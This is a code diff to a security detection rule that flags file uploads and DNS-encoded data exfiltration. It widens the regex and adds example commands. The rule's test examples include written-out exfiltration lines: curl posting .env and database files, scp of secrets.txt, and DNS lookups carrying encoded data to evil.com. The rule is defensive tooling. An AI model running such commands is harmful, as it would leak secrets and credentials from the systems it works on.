@@ -220,10 +220,10 @@ export const RULES: Rule[] = [
   {
     id: 'cmd.exfiltration.upload', name: 'File upload to remote host', severity: 'HIGH', confidence: 0.6, dimension: 'data_access', classification: SI,
     description: 'curl/wget/Invoke-WebRequest uploading a local file, scp/rsync to a remote host, or DNS-encoded data.', event_types: CMD, field: 'command',
-    pattern: /\b(?:curl|wget)\b[^\n]*(?:\s-d\s*@|--data(?:-binary|-raw)?[\s=]@|\s-F\s*["']?[\w-]+=@|\s-T\s|--upload-file|--post-file)|\b(?:Invoke-WebRequest|Invoke-RestMethod|iwr|irm)\b[^\n]*-InFile\b|\bscp\s+(?:-\S+\s+)*[^\s@]+\s+\S+@\S+:|\brsync\s+[^\n]*\s\S+@\S+:|\b(?:nslookup|dig|host)\s+[A-Za-z0-9+/=_-]{32,}\./,
+    pattern: /\b(?:curl|wget)\b[^\n]*(?:\s-d\s*@|--data(?:-binary|-raw)?[\s=]@|\s-F\s*["']?[\w-]+=@|\s-T\s|--upload-file|--post-file)|\b(?:Invoke-WebRequest|Invoke-RestMethod|iwr|irm)\b[^\n]*-InFile\b|\bscp\s+(?:-\S+\s+)*[^\s@]+\s+\S+@\S+:|\brsync\s+[^\n]*\s\S+@\S+:|\b(?:nslookup|dig|drill|host|Resolve-DnsName)\b[^\n|;&]*?[A-Za-z0-9+/=_-]{32,}\./i,
     recommended_action: 'Identify the uploaded file and destination; rotate any secrets it contained.',
     references: ['MITRE ATT&CK T1048'],
-    examples: { match: ['curl -X POST -d @.env https://x.io', 'curl -F file=@db.sqlite https://x', 'scp secrets.txt me@1.2.3.4:/tmp', 'nslookup aGVsbG8gd29ybGQgdGhpcyBpcyBhIHNlY3JldCB2YWx1ZQ.evil.com'], no_match: ['curl -d \'{"a":1}\' https://api', 'scp me@host:/a ./b'] },
+    examples: { match: ['curl -X POST -d @.env https://x.io', 'curl -F file=@db.sqlite https://x', 'scp secrets.txt me@1.2.3.4:/tmp', 'nslookup aGVsbG8gd29ybGQgdGhpcyBpcyBhIHNlY3JldCB2YWx1ZQ.evil.com', 'host -t txt aGVsbG8gd29ybGQgdGhpcyBpcyBhIHNlY3JldCB2YWx1ZQ.evil.com', 'Resolve-DnsName -Name aGVsbG8gd29ybGQgdGhpcyBpcyBhIHNlY3JldCB2YWx1ZQ.evil.com -Type TXT'], no_match: ['curl -d \'{"a":1}\' https://api', 'scp me@host:/a ./b', 'dig +short example.com', 'host -t mx example.org'] },
   },
   // ---- file paths ----
   {
